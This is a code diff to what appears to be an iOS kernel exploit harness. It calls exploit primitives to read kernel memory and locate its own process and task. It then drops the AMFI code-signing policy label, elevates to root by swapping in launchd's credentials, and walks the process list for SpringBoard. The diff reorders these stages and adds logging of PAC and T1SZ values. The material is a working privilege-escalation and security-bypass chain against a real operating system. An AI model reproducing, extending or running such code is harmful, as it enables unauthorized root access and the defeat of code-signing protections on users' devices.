@@ -29,6 +29,8 @@
 extern uint64_t controlSocketPcb;
 extern bool     gIsPACSupported;
 extern bool     gIsA18Above;
+extern uint64_t t1sz_boot;
+extern uint64_t pac_mask;
 
 typedef struct {
     const char *name;
@@ -102,6 +104,13 @@ int main(int argc, char **argv) {
                    kxp_kbase(), (uint64_t)(int64_t)kxp_kslide());
         stage_sync();
 
+        /* Real values are only valid after offsets_init() ran inside the
+         * exploit. The header print above shows the pre-init default (0). */
+        fprintf(stderr,
+                "[KXP] env: t1sz_boot=0x%llx pac_mask=0x%llx PAC=%d A18+=%d\n",
+                t1sz_boot, pac_mask, gIsPACSupported, gIsA18Above);
+        fflush(stderr);
+
         /* ---- 2. kread sanity ---- */
         {
             uint64_t magic = kxp_kread64(kxp_kbase());
@@ -123,14 +132,14 @@ int main(int argc, char **argv) {
         }
         stage_sync();
 
-        /* ---- 4. proc graph ---- */
+        /* ---- 4. proc/task self (socket->thread->proc chain, no list walk) ---- */
         {
             uint64_t self = kxp_proc_self();
-            uint64_t sb   = kxp_proc_find_name("SpringBoard");
-            rc = (self && sb) ? 0 : -1;
-            stage_add("proc walk (self + SpringBoard)", rc);
-            stage_note("self=0x%llx pid=%d | SB=0x%llx pid=%d",
-                       self, kxp_proc_pid(self), sb, sb ? kxp_proc_pid(sb) : -1);
+            uint64_t task = kxp_task_self();
+            rc = (self && task) ? 0 : -1;
+            stage_add("proc_self + task_self", rc);
+            stage_note("proc=0x%llx pid=%d task=0x%llx",
+                       self, kxp_proc_pid(self), task);
         }
         stage_sync();
 
@@ -171,7 +180,15 @@ int main(int argc, char **argv) {
         }
         stage_sync();
 
-        /* ---- 8. elevate to root ---- */
+        /* ---- 9. AMFI per-cred policy ---- */
+        {
+            int dropped = kxp_amfi_allow_self();
+            stage_add("AMFI label drop", dropped >= 0 ? 0 : -1);
+            stage_note("slot dropped: %d", dropped);
+        }
+        stage_sync();
+
+        /* ---- 9b. elevate to root (launchd ucred swap — list traversal) ---- */
         {
             kxp_elevate_root();
             rc = (getuid() == 0) ? 0 : -1;
@@ -180,11 +197,12 @@ int main(int argc, char **argv) {
         }
         stage_sync();
 
-        /* ---- 9. AMFI per-cred policy ---- */
+        /* ---- 9a. proc walk (SpringBoard) — list traversal, runs last ---- */
         {
-            int dropped = kxp_amfi_allow_self();
-            stage_add("AMFI label drop", dropped >= 0 ? 0 : -1);
-            stage_note("slot dropped: %d", dropped);
+            uint64_t sb = kxp_proc_find_name("SpringBoard");
+            rc = (sb != 0) ? 0 : -1;
+            stage_add("proc walk (SpringBoard)", rc);
+            stage_note("SB=0x%llx pid=%d", sb, sb ? kxp_proc_pid(sb) : -1);
         }
         stage_sync();
 
